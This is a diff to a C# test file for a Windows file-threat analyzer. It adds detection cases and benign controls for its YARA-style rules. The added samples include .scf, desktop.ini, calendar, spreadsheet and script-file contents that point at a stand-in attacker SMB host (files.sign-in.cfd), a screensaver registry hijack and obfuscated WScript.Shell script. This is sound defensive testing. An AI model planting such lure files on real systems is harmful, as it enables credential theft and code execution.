@@ -48,6 +48,19 @@ public sealed class WindowsFileTests
     [InlineData("a.xml", "<?xml-stylesheet href='\\\\files.sign-in.cfd\\a.xsl'?><a/>", "Plain Text", "NL-YARA-022")]
     [InlineData("a.html", "<html><a href='search-ms:query=a&crumb=location:x'>Open the invoice</a></html>", "HTML / Script Document", "NL-YARA-026")]
     [InlineData("a.html", "<html><img src='\\\\files.sign-in.cfd\\share\\a.png'></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=\"\\\\files.sign-in.cfd\\share\\a.ico\"\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=\t\\\\files.sign-in.cfd\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=file://files.sign-in.cfd/share/a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nLocalizedResourceName=@\\\\files.sign-in.cfd\\share\\a.dll,-1\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nInfoTip=@\\\\files.sign-in.cfd\\share\\a.dll,-1\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Control Panel\\Desktop]\n\"SCRNSAVE.EXE\"=\"C:\\\\Users\\\\Public\\\\a.scr\"\n", "Windows Registry File", "NL-YARA-025")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<html><img src=\"file://files.sign-in.cfd/a.png\"></html>\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<img src='\\\\\\\\files.sign-in.cfd\\\\share\\\\a.png'>\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH;VALUE=URI: \"file://files.sign-in.cfd/a.wav\"\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.xls", "<table><tr><td><img src=\"file://files.sign-in.cfd/a.png\"></td></tr></table>", "Table in a Text File (CSV)", "NL-YARA-022")]
+    [InlineData("a.xls", "<!DOCTYPE html>\r\n<table><tr><td><img src=\"file://files.sign-in.cfd/a.png\"></td></tr></table>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.wsf", "<job><script language='JScript' src='\\\\files.sign-in.cfd\\share\\a.js'/></job>", "Windows Script File (XML)", "NL-YARA-022")]
+    [InlineData("a.wsf", "<?xml version='1.0'?><job><script language='VBScript'>CreateObject(&quot;WScript.&#83;hell&quot;)</script></job>", "Windows Script File (XML)", "NL-YARA-003")]
     public void WhatAFileMakesWindowsDo_IsFound(string name, string content, string type, string rule)
     {
         // Windows writes some of them in UTF-16
@@ -88,6 +101,20 @@ public sealed class WindowsFileTests
     [InlineData("a.reg", "a:3:{s:4:\"name\";s:12:\"pear.php.net\";}", ThreatVerdict.Benign)]
     [InlineData("a.theme", "[Theme]\r\nDisplayName=Garden\r\n", ThreatVerdict.Benign)]
     [InlineData("a.html", "<html><p>Our garden opens in March. Bring gloves, seeds and good shoes.</p><a href='file://fileserver/share/a.docx'>Plan</a></html>", ThreatVerdict.Benign)]
+    [InlineData("a.theme", "[Theme]\r\nDisplayName=@%SystemRoot%\\System32\\themeui.dll,-2013\r\n[boot]\r\nSCRNSAVE.EXE=%SystemRoot%\\system32\\ssText3d.scr\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Control Panel\\Desktop]\n\"SCRNSAVE.EXE\"=\"scrnsave.scr\"\n", ThreatVerdict.Benign)]
+    [InlineData("a.msc", "<MMC_ConsoleFile><Icon Index='0' File='C:\\Windows\\system32\\filemgmt.dll'><Image/></Icon></MMC_ConsoleFile>", ThreatVerdict.Benign)]
+    [InlineData("a.msc", "<MMC_ConsoleFile><Path>C:\\Users\\Public\\update.dll</Path></MMC_ConsoleFile>", ThreatVerdict.Unknown)]
+    [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>C:\\Users\\Public\\update.exe /mode ,1</DeepLink></PCSettings>", ThreatVerdict.Unknown)]
+    [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>C:\\Users\\Public\\update.cpl</DeepLink></PCSettings>", ThreatVerdict.Unknown)]
+    [InlineData("a.odc", "<html><odc:ConnectionString>Data Source=pbiazure://api.powerbi.com;Identity Provider=https://login.microsoftonline.com/common</odc:ConnectionString></html>", ThreatVerdict.Unknown)]
+    [InlineData("a.csv", "name;note\r\nAna;\"- open|closed! see list\"\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.xls", "<table border=1><tr><td>Name</td><td>Sum</td></tr><tr><td>Ana</td><td>-5|3</td></tr></table>", ThreatVerdict.Benign)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nLOCATION:\\\\files.sign-in.cfd\\share\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nDESCRIPTION:The plan is at file://files.sign-in.cfd/plan.docx\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.wsf", "<job><script language='JScript' src='https://files.sign-in.cfd/a.js'/></job>", ThreatVerdict.Unknown)]
+    [InlineData("a.wsf", "<job><script language='JScript'>WScript.Echo(1);</script></job>", ThreatVerdict.Benign)]
+    [InlineData("a.sct", "<!DOCTYPE a [<!ENTITY % b 'c'>%b;]><scriptlet><script>var a = 1;</script></scriptlet>", ThreatVerdict.Unknown)]
     [InlineData("a.txt", "Windows can open search-ms: and ms-msdt: links, and \\\\files.example.org\\share is a share.", ThreatVerdict.Benign)]
     public void OrdinaryFiles_AreNotSuspicious(string name, string content, ThreatVerdict verdict)
     {
@@ -95,6 +122,23 @@ public sealed class WindowsFileTests
 
         Assert.DoesNotContain(result.MatchedRules, r => r.Severity == "High");
         Assert.True(result.Verdict == verdict, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
+    }
+
+    /// <summary>A parameter in front of the address can be of any length.</summary>
+    [Fact]
+    public void LongParameterInAnInvitation_DoesNotHideTheAddress() => Assert.Contains(
+        Analyzer.Analyze("a.ics", Encoding.ASCII.GetBytes($"BEGIN:VCALENDAR\r\nATTACH;X-A={new string('a', 5000)}:\\\\files.sign-in.cfd\\a.wav\r\nEND:VCALENDAR\r\n")).MatchedRules, r => r.RuleId == "NL-YARA-022");
+
+    /// <summary>Excel opens a page with everything in it by the name of a spreadsheet, whatever its first line is.</summary>
+    [Theory]
+    [InlineData("From: <Saved by Windows Internet Explorer 11>\r\n")]
+    [InlineData("X-Document-Type: Workbook\r\n")]
+    public void WebArchiveWithTheNameOfASpreadsheet_IsReadAsOne(string firstLine)
+    {
+        var page = Convert.ToBase64String(Encoding.ASCII.GetBytes("<html><table><tr><td><img src='file://files.sign-in.cfd/a.png'></td></tr></table></html>"));
+        var result = Analyzer.Analyze("a.xls", Encoding.ASCII.GetBytes($"{firstLine}MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=\"b\"\r\n\r\n--b\r\nContent-Type: text/html\r\nContent-Transfer-Encoding: base64\r\n\r\n{page}\r\n--b--\r\n"));
+
+        Assert.Contains(result.MatchedRules, r => r.RuleId is "NL-YARA-022" or "NL-MAIL-009");
     }
 
     [Theory]
